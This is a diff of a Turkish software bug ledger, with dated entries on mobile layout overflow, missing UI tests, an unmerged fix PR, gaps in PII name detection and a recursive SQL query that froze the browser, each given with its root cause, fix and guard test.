+**Nerede:** `server/app.js` › `/api/oturum/soru`, `/api/oturum/degerlendir`; `src/cekirdek/oturum.js` › `bul`
+**Ne oldu:** Soru ve değerlendirme istekleri yalnız `oturumId` ile çalışıyor, oturumu açan ziyaretçi denetlenmiyor. Kimlik 144 bit rastgele olduğu ve hiçbir uç listelemediği için tahmin edilemez; sızarsa (ekran paylaşımı, günlük) başkası soru hakkını harcayabilir ya da raporu alabilir.
+**Kök neden:** Oturum kimliği taşıyıcı jeton gibi kullanılıyor.
+**Nasıl yakalandı:** Kod okuma.
+**Düzeltme:** Yapılmadı (risk düşük, oturumlar 45 dk yaşıyor ve kişisel veri taşımıyor).
+**Kural:** Kayda erişim kaydın sahibine göre denetlenir (defter #331).
+**Koruma:** Otomatik değil: bilinçli kabul edilirse not olarak kalır.
+**Anahtar:** oturum kimliği, sahiplik, jeton
+
+### Kıvılcım: telefonda (360 px) alt menü yazıları taşıyordu
+**Etiket:** proje=kivilcim-zihin-oyunlari · tarih=2026-12-18 · ciddiyet=orta · bulan=on-kontrol · uygulanir=hepsi
+**Nerede:** `style.css` › `.sidebar nav button span`
+**Ne oldu:** 360 px'te "Yolculuğum" "Favorilerim"in üstüne biniyor, "Favorilerim" ekrandan taşıyordu; masaüstünde "Bugün" yazısı 20 px'lik kutuya sığmıyordu.
+**Kök neden:** Simge için yazılan `font-size:18–19px; width:20px` kuralı düğmedeki yazı `span`'ine de uyguluyordu.
+**Nasıl yakalandı:** Yeni ekran testi (`duzen`), ekran görüntüsüyle doğrulandı.
+**Düzeltme:** kivilcim-zihin-oyunlari#28 (açık): yazı `span`'i kendi genişliğini alır, telefonda 12 px; dört düğme eşit paylaşır; masaüstünde menü yazısı 14 px (CI yazı tipinde 18 px "Oyun kütüphanesi" menüden taşıyordu).
+**Kural:** Kullanıcının göreceği yazı en dar desteklenen genişlikte (360 px) iki dilde denenir.
+**Koruma:** `tests/ekran/ekran.json` › duzen (6 ekran, iki dil, 360/390/1366 px), her PR'da.
+**Anahtar:** taşma, alt menü, telefon, 360 px
+
+### ShiftFlow (demo): geniş ekranda tablo sığarken "→ 6 sütun daha: tabloyu yana kaydırın" yazıyordu
+**Etiket:** proje=ShiftFlow · tarih=2026-12-18 · ciddiyet=orta · bulan=kor-test-yeni-kullanici · uygulanir=statik
+**Nerede:** `web/app.js` › `scrollHint()`.
+**Ne oldu:** 1280-1350 px'te örnek pivot (5 sütun, `scrollWidth == clientWidth`) için ipucu görünür ve "6 sütun daha" diyor; yeni kullanıcı olmayan sütunları arıyor.
+**Kök neden:** `th.offsetLeft` tablonun değil sayfadaki konumlandırılmış atanın kenarından ölçülüyor; tablo sağ sütunda (x=623) durunca her sütun `scrollLeft + clientWidth` (632) sınırının dışında sayıldı. Telefonda tablo sol kenarda olduğu için mevcut test (`test_telefonda_tablo_kaydirma_ipucu_ve_bildirim`) bunu görmedi.
+**Nasıl yakalandı:** Yeni kullanıcı turu, sayfa metni; `getBoundingClientRect` ölçümüyle doğrulandı.
+**Düzeltme:** Sütun ve tablo kenarı ekran konumuyla (`getBoundingClientRect`) karşılaştırılır.
+**Kural:** Kaydırma/görünürlük hesabında `offsetLeft` kullanılmaz ya da offsetParent'ın kaydırılan kap olduğu doğrulanır; düzen testi en az iki genişlikte koşar.
+**Koruma:** `tests/test_web_on_test_18_ara.py` › `test_genis_ekranda_tasma_yokken_kaydirma_ipucu_cikmaz` (eski kodda kırmızı), `test_telefonda_ipucu_gercekten_gizli_sutun_sayisini_soyler`, her PR'da.
+**Anahtar:** kaydırma ipucu, offsetLeft, offsetParent, geniş ekran
+
+### Sırdaş: defterde "düzeltildi" yazan 15 kritik kaydın düzeltmesi ana dalda yok; PR #32 çakışmalı kaldı
+**Etiket:** proje=sirdas · tarih=2026-12-18 · ciddiyet=kritik · bulan=on-kontrol · uygulanir=hepsi
+**Nerede:** Hata defteri #164–#175, #301–#306, #506; PR #32 (`claude/cok-gozlu-16-ara`, 16 Aralık 02:00), korumaları `test/acik-kalan.test.js`, `test/geri-acma.test.js`, `test/ikinci-inceleme.test.js`, `test/gidis-donus.test.js` ana dalda yok.
+**Ne oldu:** Canlıdaki 1.2.8'de defterin düzeltildi dediği sızıntı ve bozulma hataları (seçilmemiş hücrelerin yeniden yazılıp bozulması, "açık değer yok" yeşil yazısının değer başka yazılışla açıkken çıkması, görsel baytlarının dosyada kalması, örnek anahtarın kullanıcı verisine karışması, yenilemede anahtarın uyarısız silinmesi…) duruyor. #32 CI'da yeşildi ama 17 Aralık'ta birleşen #34 (1.2.8) ile 7 dosyada çakıştı (`mergeable_state: dirty`).
+**Kök neden:** Çok gözlü tarama PR'ı birleştirilmeden başka bir PR aynı dosyalara girdi; deftere yazım PR açılınca yapıldı. Zimmet #318 ve Bütçe #49 ile aynı örüntü (tekrar).
+**Nasıl yakalandı:** Ön kontrol, Koruma dosyalarının `origin/main`'de aranması; `gh api pulls/32` → `dirty`.
+**Düzeltme:** sirdas#35: #32 ana dalla birleştirildi, çakışmalar çözüldü (bulgu 2) ve #32'nin karesel geri açması düzeltildi (bulgu 3); bütün testler ve duman testi yeşil. #35 birleşince #32 kapatılır. Soru 1.
+**Kural:** Defterdeki "düzeltildi" kaydı ana dala girince kesinleşir; ön kontrol Koruma dosyasını ana dalda arar; aynı dosyalara dokunan ikinci PR, açık olan ilkini önce birleştirir ya da kendine alır.
+**Koruma:** Otomatik değil (merkezde hata defteri denetimine "Koruma dosyası ana dalda var mı" önerildi, Bütçe kaydında da).
+**Anahtar:** birleşmemiş PR, çakışma, dirty, tekrar, Zimmet #318, Bütçe #49
+
+### Sırdaş: otomatik tespit sık bir Türkçe ilk adı ("Şükrü") ve tamamen küçük harfli adı kaçırıyor
+**Etiket:** proje=sirdas · tarih=2026-12-18 · ciddiyet=orta · bulan=hoyrat-test · uygulanir=hepsi
+**Nerede:** `src/core.js` › `NAMES` (erkek ~73, kadın ~66 ad) ve ad tanıma.
+**Ne oldu:** "Şükrü Güneş geldi." ve "ŞÜKRÜ GÜNEŞ geldi." olduğu gibi kaldı; "gülşen yıldırım izinli." olduğu gibi kaldı. Listede olan adlar her yazılışta gizleniyor.
+**Kök neden:** Ad listesi sınırlı; küçük harfli adda büyük harf ipucu yok. README "Bilinen sınırlar" ve `docs/PII_OLCUM.md` bunu söylüyor (zor biçim recall %80); arayüz göndermeden önce gözden geçirme istiyor.
+**Nasıl yakalandı:** Bağımsız sızıntı denemesi (5 metin, 14 gizli değer).
+**Düzeltme:** Yapılmadı (bilinen sınır, kural tabanlı tespitin tasarım kararı). İstenirse ad listesine sık adlar (Şükrü, Cemile, Nevzat…) eklenip `test/pii-olcum.test.js` yeniden ölçülür.
+**Kural:** Kural tabanlı kişisel veri tespiti kullanıcıya her zaman "gözden geçir" der; ölçüm setine sahadan sık adlar eklenir.
+**Koruma:** `test/pii-olcum.test.js` (eşikler), her PR'da.
+**Anahtar:** kişisel veri tespiti, ad listesi, küçük harf, recall
 
 ## Sunucu, yük ve yayın
 
@@ -5780,6 +6825,204 @@ Yeni kayıt biçimi: `### Kısa başlık`, hemen altında **Etiket** satırı, s
 **Kural:** Ana dalda bir terim değişikliği varken uzun yaşayan dal birleştirilince, yalnız çakışan bloklara değil dalın eklediği bütün satırlara eski terim için bakılır.
 **Koruma:** `tests/tarayici/duman_test.py` (görünen metni arar) her PR'da; terim taraması otomatik değil (eski terimin yasaklanması alan sözcüğü "şef" kod adlarında sürdüğü için yanlış alarm verir).
 **Anahtar:** birleşme, terim değişikliği, vardiya amiri, şef, sessiz birleşme
+
+### Ölçü Eleği: measure Sieve: uzun dosya yolu uyarısı telefonda sayfayı taşırdı
+**Etiket:** proje=measure-sieve · tarih=2026-12-18 · ciddiyet=dusuk · bulan=hoyrat-test · uygulanir=hepsi
+**Nerede:** `web/app.css` › `.notice`
+**Ne oldu:** Boşluksuz uzun yol içeren uyarı 390 px'te sayfayı 401 px'e genişletti.
+**Kök neden:** `.notice` içinde satır kırma yoktu; kısa adlı uyarılarla hiç görülmemişti.
+**Nasıl yakalandı:** Yeni uyarıyı telefonda açınca `scrollWidth` 401.
+**Düzeltme:** `.notice { overflow-wrap: anywhere }`. PR #31.
+**Kural:** Kullanıcı verisinden gelen metin (dosya adı, yol) görünen her yerde boşluksuz uzun kelimeyle denenir (defter #38).
+**Koruma:** Otomatik değil: ekran testi dosya yükleyemiyor (adımlar yalnız JS); hoyrat `dosya` bölümü haftalık koşuya eklenirse yakalar.
+**Anahtar:** taşma, dosya yolu, telefon, Measure Sieve
+
+### Kıyas: ortak ekran testi ayarı (`tests/ekran/ekran.json`) yok
+**Etiket:** proje=kiyas · tarih=2026-12-18 · ciddiyet=yuksek · bulan=on-kontrol · uygulanir=hepsi
+**Nerede:** depo kökü
+**Ne oldu:** Ortak ekran testi kurulmamış (defter #10, #255); yerine projeye özel `tests/arayuz_test.py` (gerçek Chromium, 390 px, TR/EN, sayfa hatası) CI'da koşuyor.
+**Kök neden:** Proje ortak şablondan önce kendi arayüz testini yazmış.
+**Nasıl yakalandı:** `git ls-tree origin/main | grep tests/ekran/` boş.
+**Düzeltme:** Bilinçli ertelendi (gece süresi; mevcut test düzen, dil ve sayfa hatasını kapsıyor). Soru 2.
+**Kural:** Arayüzlü depoda `tests/ekran/ekran.json` yoksa bu bir bulgudur.
+**Koruma:** Yok (karar bekliyor).
+**Anahtar:** ekran testi, arayuz_test, Kıyas
+
+### WDL: telefonda iki yazı alanı okunmayacak kadar dardı
+**Etiket:** proje=warehouse-decision-lab · tarih=2026-12-18 · ciddiyet=dusuk · bulan=on-kontrol · uygulanir=hepsi
+**Nerede:** Toplama simülasyonu › "Öneri için koridorlar" (`#ppFilter`, 70 px) ve Parametreler › dalga saatleri listesi (87 px), 360 px.
+**Ne oldu:** Şablonun güncel `ekran_testleri.py` kopyası (dar yazı alanı kuralı) iki bulgu verdi; depodaki kopya eskiydi (`tara.py`: "şablon kopyası kaynağından ayrılmış").
+**Kök neden:** `3fr 1fr` formu telefonda tek sütuna inmiyordu; parametre tablosundaki metin alanı 110 px sütuna sıkışıyordu.
+**Nasıl yakalandı:** `ekran_testleri.py` (güncel şablon) › duzen.
+**Düzeltme:** 820 px altında `3fr 1fr` formu tek sütun; parametre metin alanı en az 120 px. Kopya şablonla eşitlendi.
+**Kural:** (var) Ortak ekran testinin kopyası şablonla aynı tutulur.
+**Koruma:** `tests/ekran/ekran_testleri.py` › duzen, her PR'da.
+**Anahtar:** telefon, dar alan, min-width, ekran testi, şablon kopyası
+
+### WDL: yeni kullanıcı için "Pareto üssü" gibi açıklamasız terimler
+**Etiket:** proje=warehouse-decision-lab · tarih=2026-12-18 · ciddiyet=dusuk · bulan=kor-test-yeni-kullanici · uygulanir=hepsi
+**Nerede:** Toplama Simülasyonu › Sipariş seti formu.
+**Ne oldu:** Yeni kullanıcı turu (1280 ve 390 px): karşılama ekranı net ("Örnek veriyle dene" doğrudan simülasyona götürüyor, menü telefonda düğmeyle açılıyor, yatay taşma 0). Ancak sentetik sipariş formunda "Pareto üssü" açıklamasız; ne işe yaradığını alanı bilmeyen anlamaz. Telefonda bilgi balonu birkaç saniye "Sentetik / CSV yükle" düğmelerini örtüyor.
+**Kök neden:** Uzman terimi ipucusuz.
+**Nasıl yakalandı:** Yeni kullanıcı turu (Playwright, ekran görüntüsü).
+**Düzeltme:** Yapılmadı (metin; kör testte Yusuf'un gözüyle birlikte bakılsın).
+**Kural:** Hesabı değiştiren uzman terimi yanında bir cümlelik ipucu taşır.
+**Koruma:** Otomatik değil (metin yargısı).
+**Anahtar:** yeni kullanıcı, terim, ipucu, Pareto
+
+### Teşvik Laboratuvarı: telefonda Ekip sekmesi ve uzun kural adı yana taştı
+**Etiket:** proje=tesvik-laboratuvari · tarih=2026-12-18 · ciddiyet=dusuk · bulan=hoyrat-test · uygulanir=hepsi
+**Nerede:** Ekip sekmesi (parametre tablosu açıkken), Kural sekmesi çipleri.
+**Ne oldu:** 360 px'te "Tip parametreleri" açılınca `details` ızgara öğesi tabloyla 1.104 px'e genişledi, bütün ortam alanları ekrandan taştı; 60 harflik kural adı "Kurallar" satırını 21–72 px taşırdı.
+**Kök neden:** Izgara öğesinde `min-width: auto` (hata defteri 604).
+**Nasıl yakalandı:** `tests/ekran` › duzen; hoyrat yazı ve maymun (tohum 18).
+**Düzeltme:** `.param { min-width: 0 }`, `.kurallar` tek `minmax(0, 1fr)` sütun.
+**Kural:** (var, 604).
+**Koruma:** `tests/ekran` › duzen, her PR'da; hoyrat elle.
+**Anahtar:** taşma, min-width, ızgara, details, telefon
+
+### Duruş: başka yapıdaki JSON "0 kayıt içe aktarıldı" dedi
+**Etiket:** proje=durus-ergonomi · tarih=2026-12-18 · ciddiyet=dusuk · bulan=hoyrat-test · uygulanir=hepsi
+**Nerede:** Kayıtlar › Yedekten içe aktar.
+**Ne oldu:** `{"items":[null,1,{}], ...}` gibi Duruş yedeği olmayan bir dosya hata değil "0 kayıt içe aktarıldı" iletisi verdi; aynı yedeği ikinci kez yüklemekle aynı ileti.
+**Kök neden:** Eski sürüm biçimi (`items`) dalı, içinde geçerli öğe olmasa da dosyayı yedek sayıyor.
+**Nasıl yakalandı:** Hoyrat dosya bölümü (`json: başka yapı`).
+**Düzeltme:** Yapılmadı (ucuz ama ileti metni ürün dili; sonraki PR'a).
+**Kural:** Sıfır öğe alındığında "zaten var" ile "bu dosya yedek değil" ayrı söylenir.
+**Koruma:** Yok.
+**Anahtar:** içe aktarma, ileti, sıfır kayıt
+
+### Zaman Etüdü: boşluksuz uzun adım adı ölçüm ekranını 9820 px taşırdı
+**Etiket:** proje=video-zaman-etudu · tarih=2026-12-18 · ciddiyet=dusuk · bulan=hoyrat-test · uygulanir=hepsi
+**Nerede:** Ölçüm sekmesi › "Sıradaki kayıt" (`.now`, `#now-step`).
+**Ne oldu:** 600 harflik boşluksuz adım adıyla kutu ekranın 9820 px dışına taştı.
+**Kök neden:** Esnek kutunun `min-width` değeri içeriğe göre büyüyordu; adım adı sarılmıyordu.
+**Nasıl yakalandı:** Hoyrat yazı bölümü (tohum 20261218).
+**Düzeltme:** `.now { min-width: 0 }`, `.now strong { overflow-wrap: anywhere }`. Aynı tohumla ölçüm ekranı yeniden: 0 bulgu. PR #53.
+**Kural:** Kullanıcının yazdığı ad gösterilen her esnek kutuda `min-width: 0` ve sarma.
+**Koruma:** Haftalık `hoyrat.yml` (yazı bölümü); her PR'da değil.
+**Anahtar:** taşma, uzun ad, flex, ölçüm ekranı
+
+### Kesit SQL: durma koşulu olmayan özyinelemeli CTE sekmeyi kalıcı donduruyor
+**Etiket:** proje=kesit-sql · tarih=2026-12-18 · ciddiyet=yuksek · bulan=hoyrat-test · uygulanir=statik
+**Nerede:** `dialect.js` › `execOne`; bütün editörler (ders, serbest çalışma, Arena)
+**Ne oldu:** `WITH RECURSIVE r(n) AS (SELECT 1 UNION ALL SELECT n+1 FROM r) SELECT COUNT(*) FROM r` sekmeyi 60 sn'yi aşkın dondurdu, sekme kapatılmadan kurtulunmuyor. Öğrencinin en sık yaptığı özyineleme hatası. 3'lü çapraz birleştirmenin satırları da bellekte sınırsız birikiyordu.
+**Kök neden:** sql.js sayfanın ana iş parçacığında çalışıyor; SQLite'ın `progress_handler`/`interrupt` işlevleri sql.js derlemesinde dışa açık değil. T-SQL `WHILE` için 5000 tur sınırı vardı, özyinelemeli CTE için yoktu.
+**Nasıl yakalandı:** Hoyrat deneme: serbest çalışmada sonsuz özyineleme, Playwright 60 sn zaman aşımı.
+**Düzeltme:** `ozyKoru`: özyinelemeli her CTE'nin son (özyinelemeli) üyesine `ozy_tur_()` koşulu eklenir; 1.000.000 satırda anlaşılır Türkçe hata. Sonuç 2.000.000 satırı aşınca durdurulur. Ekranda gösterilen "Motorun çalıştırdığı SQL" değişmez. Çözümünde WITH+UNION olan 81 alıştırma/pratik eski ve yeni motorda aynı sonucu verdi.
+**Kural:** Tarayıcıda kullanıcı kodu çalıştıran her alan sonsuz döngüye karşı sınır ya da durdur düğmesi taşır (Kesit Python Web Worker + Durdur ile yapıyor).
+**Koruma:** `tests/ozyineleme.cjs`, her PR'da (`progress-quality.yml`): sorgu ayrı süreçte 60 sn sınırla koşar; eski kodda 4 durum donma ile kırmızı.
+**Anahtar:** sonsuz döngü, özyinelemeli CTE, sql.js, donma Kalan sınır (soru 1): tek adımda çok uzun süren sorgu (ör. `SELECT COUNT(*) FROM orders a, orders b, orders c`, 750 milyon satır) hâlâ sekmeyi dakikalarca dondurabilir; tam çözüm motoru Web Worker'a taşımak.
+
+### Kesit SQL: serbest çalışma telefonda yana taşıyor
+**Etiket:** proje=kesit-sql · tarih=2026-12-18 · ciddiyet=orta · bulan=hoyrat-test · uygulanir=statik
+**Nerede:** `#serbest`, 390 px
+**Ne oldu:** Sayfa 414 px genişliğe çıktı (şema paneli), yatay kaydırma.
+**Kök neden:** Telefon kuralı `.pg{grid-template-columns:1fr}`; `1fr`'nin alt sınırı içerik genişliği.
+**Nasıl yakalandı:** 10 ekran × 2 genişlikte taşma taraması.
+**Düzeltme:** `minmax(0,1fr)` (PR'da).
+**Kural:** 480: telefon genişliğinde taşma ölçülür.
+**Koruma:** otomatik değil: ekran testi (`duzen`) kurulunca yakalar.
+**Anahtar:** taşma, grid, 390
+
+### Kesit İstatistik: telefonda 34 atölye sayfasının hepsi yana taşıyor
+**Etiket:** proje=kesit-istatistik · tarih=2026-12-18 · ciddiyet=orta · bulan=hoyrat-test · uygulanir=statik
+**Nerede:** `#lab/<atölye>`, 390 px
+**Ne oldu:** Sayfa 554 px'e çıkıyor; "Önce tahmin et" metni ve veri alanı sağdan kesiliyor, yatay kaydırma gerekiyor.
+**Kök neden:** `.workshop-layout` telefonda `grid-template-columns:1fr`; `1fr`'nin alt sınırı içerik (metin alanının doğal genişliği).
+**Nasıl yakalandı:** Taşma taraması + ekran görüntüsü.
+**Düzeltme:** `minmax(0,1fr)` ve ızgara çocuklarında `min-width:0` (`learning-v3.css` sonu). 34/34 artık 390 px.
+**Kural:** 480: telefon genişliğinde taşma ölçülür.
+**Koruma:** `tests/tarayici_on_test.py` › atölye taşması, her PR'da (34 atölyenin hepsini gezer; eski kodda 34/34 kırmızı).
+**Anahtar:** taşma, grid, telefon
+
+### Aday Atölyesi: sunucunun genel ret iletisi hangi alanın uzun olduğunu söylemiyor
+**Etiket:** proje=aday_atolyesi · tarih=2026-12-18 · ciddiyet=dusuk · bulan=on-kontrol · uygulanir=hepsi
+**Nerede:** `server/pilot-service.mjs` › `text()` ("Gerekli alanları ve uzunluklarını kontrol et.")
+**Ne oldu:** Sınırı aşan alan reddediliyor ama ileti alanı adlandırmıyor. Ekrandaki her yazı kutusunda aynı sınır `maxlength` olarak var, bu yüzden normal kullanımda görünmüyor; yalnız eski sekme ya da doğrudan istekte çıkar.
+**Kök neden:** Ortak doğrulayıcı alan adı almıyor.
+**Nasıl yakalandı:** Kod okuma (defter #7 kuralı).
+**Düzeltme:** Yapılmadı (düşük; istemci sınırları aynı).
+**Kural:** Alınmayan girdinin hangisi olduğu o anda söylenir (defter #7, #39).
+**Koruma:** Otomatik değil: ekran `maxlength` ile aynı sınırı uyguluyor; sunucu iletisi ayrıca test edilmiyor.
+**Anahtar:** ret iletisi, uzunluk sınırı
+
+### İngilizce Atölyesi: arayüzlü depoda ekran testi (tests/ekran/ekran.json) yoktu
+**Etiket:** proje=ingilizce-ogrenme-atolyesi · tarih=2026-12-18 · ciddiyet=yuksek · bulan=on-kontrol · uygulanir=hepsi
+**Nerede:** `tests/ekran/`
+**Ne oldu:** Depoda çok sayıda özel tarayıcı testi var ama ortak ekran testi (düzen, sayı eşitliği, dosya, rastgele kullanım) yoktu.
+**Kök neden:** Depo kendi sohbetinde yürüdüğü için ekran testi yayılımına girmemiş.
+**Nasıl yakalandı:** Ön kontrol (defter #10, #52).
+**Düzeltme:** ingilizce-ogrenme-atolyesi#44 (açık): `tests/ekran/` (ortak araç kopyası + `ekran.json`: 10 ekranın düzeni 360/390/1366 px, README'deki 4.702 YDS sözlüğü sayısı, Profil › Ayarlar'daki yedek dosyası, tohumlu dolaşmada `undefined/NaN` kuralı; dil, sayı alanı, taslak ve boş form gerekçesiyle `yok`) ve ayrı CI işi (`ekran`, 15 dk). 13 denetim, 0 bulgu. YDS sözlük satırında kalın sözcüğün 5 px taşması görsel olarak sorun çıkarmıyor (satır ikiye kırılıyor), `.yzh > span` düzen denetiminden çıkarıldı.
+**Kural:** Arayüzlü depoda `tests/ekran/ekran.json` yoksa bulgudur (defter #10).
+**Koruma:** `ingilizce-ogrenme-atolyesi/.github/workflows/kontroller.yml` › `ekran` işi, her PR'da.
+**Anahtar:** ekran testi, kapsam, CI
+
+### İngilizce Atölyesi: belgelerde hikâye ve sınav sorusu sayıları eskimişti
+**Etiket:** proje=ingilizce-ogrenme-atolyesi · tarih=2026-12-18 · ciddiyet=dusuk · bulan=on-kontrol · uygulanir=hepsi
+**Nerede:** `docs/PROJE.md`, `docs/MULAKAT.md`
+**Ne oldu:** İki belge "155 hikâye" diyordu (README ve uygulama 165); PROJE "1.168 özgün sınav sorusu" diyordu, bankada 1.622 soru (1.219 kayıt; okuma ve boşluk doldurma kayıtları birden çok soru taşıyor).
+**Kök neden:** İçerik büyüdükçe belge sayıları elle güncellenmemiş.
+**Nasıl yakalandı:** Çalışan uygulamada `STORIES`, `DLG`, `__EXB` sayıldı.
+**Düzeltme:** ingilizce-ogrenme-atolyesi#44 (açık): 165 hikâye, 1.622 soru.
+**Kural:** Belgedeki sayılar içerikle karşılaştırılır.
+**Koruma:** Kısmen: ekran testi README'deki YDS sözlüğü sayısını denetliyor; belgedeki öbür sayılar için betik yok.
+**Anahtar:** belge, sayı, hikâye, sınav sorusu
+
+### İngilizce Atölyesi: YDS sözlüğünde uzun sözcük satır kutusunu 5 px aşıyor
+**Etiket:** proje=ingilizce-ogrenme-atolyesi · tarih=2026-12-18 · ciddiyet=dusuk · bulan=on-kontrol · uygulanir=hepsi
+**Nerede:** YDS sözlüğü listesi, `.yzh > span` (360 px)
+**Ne oldu:** "accommodate" kalın yazıldığında ayrılan alandan 5 px geniş; ekran görüntüsünde çakışma yok, tür kısaltması alt satıra iniyor.
+**Kök neden:** Esnek satırda sözcük sütununa sabit pay.
+**Nasıl yakalandı:** Ekran testi `duzen`, ekran görüntüsüyle doğrulandı.
+**Düzeltme:** Yapılmadı (görsel etkisi yok); düzen denetiminden çıkarıldı.
+**Kural:** Bilerek taşan öğe denetimden gerekçesiyle çıkarılır.
+**Koruma:** Otomatik değil: `duzen_haric`.
+**Anahtar:** taşma, YDS sözlüğü
+
+### İngilizce Atölyesi: dilbilgisi aramasına boşluksuz uzun metin sayfayı 10.000 px yana taşırıyordu
+**Etiket:** proje=ingilizce-ogrenme-atolyesi · tarih=2026-12-18 · ciddiyet=orta · bulan=hoyrat-test · uygulanir=hepsi
+**Nerede:** Dilbilgisi › konu araması, arama metnini yineleyen `p.gh` ("“…” için sonuç")
+**Ne oldu:** Arama kutusuna boşluksuz 600 harf yazılınca başlık kırılmadı, `p.gh` 10.409 px taştı ve sayfa yana kaydı.
+**Kök neden:** Kullanıcının yazdığı metin `.gh` içinde kırılmayan sözcük olarak basılıyordu.
+**Nasıl yakalandı:** `hoyrat.py --yalniz yazi --tohum 20261218`.
+**Düzeltme:** ingilizce-ogrenme-atolyesi#44 (açık): `.gh { overflow-wrap:anywhere }` (`index.html` satır içi stil), SW önbellek adı v34.
+**Kural:** Kullanıcının yazdığı metin görünen her yerde boşluksuz uzun kelimeyle denenir (defter #38).
+**Koruma:** `tests/ekran/ekran.json` › esit › "Dilbilgisi araması: boşluksuz 600 harf ekranı taşırmaz", her PR'da; eski stilde kırmızı denendi.
+**Anahtar:** taşma, arama, uzun kelime, hoyrat
+
+### Site: hesaplayıcı hata rozeti uzun girdiyi alıntılayıp sayfayı 8.000 px yana taşırıyordu
+**Etiket:** proje=ysfdurak.com · tarih=2026-12-18 · ciddiyet=orta · bulan=hoyrat-test · uygulanir=statik
+**Nerede:** Zaman Etüdü ve Hat Dengeleme rehberlerindeki hesaplayıcı (`public/js/hesaplayicilar.js` ret iletisi, `src/styles/global.css` › `.guide .ka-rozet`)
+**Ne oldu:** Gözlem/istasyon alanına boşluksuz 600 harf yazılınca ret iletisi ("Gözlemler (saniye): “WWW…”") kırılmadı; 360 px'te sayfa 8.006 px yana kaydı. Ret doğruydu, yalnız ileti ekranı bozdu.
+**Kök neden:** Rozet `inline-block`, genişlik sınırı ve sözcük kırma yoktu.
+**Nasıl yakalandı:** `hoyrat.py --yalniz yazi --tohum 20261218`.
+**Düzeltme:** ysfdurak.com#419 (açık): `.ka-rozet { max-width:100%; overflow-wrap:anywhere }`.
+**Kural:** Kullanıcının yazdığı metin görünen her yerde, hata iletisinin içinde de, boşluksuz uzun kelimeyle denenir (defter #38).
+**Koruma:** `scripts/test_sayfa_davranisi.py` › `test_uzun_hatali_girdi_ekrani_tasirmaz`, her PR'da (site kontrolü); eski derlemede kırmızı denendi.
+**Anahtar:** hesaplayıcı, hata rozeti, taşma, uzun kelime, hoyrat
+
+### Site: NIOSH hesaplayıcısında kaldırma sıklığı seçenekleri yalnız sayı (ekran testi uyarısı)
+**Etiket:** proje=ysfdurak.com · tarih=2026-12-18 · ciddiyet=dusuk · bulan=on-kontrol · uygulanir=statik
+**Nerede:** `niosh-kaldirma-denklemi` › "Dakikadaki kaldırma sayısı" listesi
+**Ne oldu:** Ortak `duzen` denetimi "yazısız ölçek değeri" dedi: seçenekler 0,5 / 1 / 2 / 3 … biçiminde, uçlar yazılı ("0,2 ya da daha az", "15'ten fazla"). Alan adı birimi söylediği için anlam kaybı yok; yalnız denetimin kalıbına uymuyor.
+**Kök neden:** Değer kendisi ölçü (kaldırma/dk), etiket değil.
+**Nasıl yakalandı:** `ekran_testleri.py --yalniz duzen`.
+**Düzeltme:** Yapılmadı; site ekran testi yazılırsa `olcek_haric` ile gerekçesiyle çıkarılmalı ya da seçeneklere "/dk" eklenmeli.
+**Kural:** Sayı seçeneği anlamını ya kendi yazısında ya alan adında taşır.
+**Koruma:** Otomatik değil.
+**Anahtar:** NIOSH, seçenek, ölçek
+
+### Sentetik Veri Atölyesi: veri sözlüğünde "int (null)" genel kullanıcıya bir şey söylemiyordu
+**Etiket:** proje=sentetik-veri-atolyesi · tarih=2026-12-18 · ciddiyet=dusuk · bulan=hoyrat-test · uygulanir=hepsi
+**Nerede:** `web/js/paket.js` › `sozlukMd` (README ve "Veri sözlüğü" sekmesi).
+**Ne oldu:** Boş olabilen sütunun türü `datetime (null)` yazıyordu; hoyrat bunu "ekranda kalmış null" diye işaretledi, SQL bilmeyen kullanıcı için de anlamsız.
+**Kök neden:** Veritabanı gösterimi genel kitleye çevrilmeden kalmış.
+**Nasıl yakalandı:** Hoyrat maymun, tohum 20261218, adım 10 ("Veri sözlüğü").
+**Düzeltme:** sentetik#22: `(boş olabilir)` / `(nullable)`.
+**Kural:** Ekranda kalan teknik gösterim (null, NaN) ya kullanıcının diline çevrilir ya da açıklanır.
+**Koruma:** Hoyrat (haftalık) "ekranda kalmış değer" denetimi.
+**Anahtar:** null, veri sözlüğü, genel kitle
 
 ## Claude'un çalışma ortamı
 
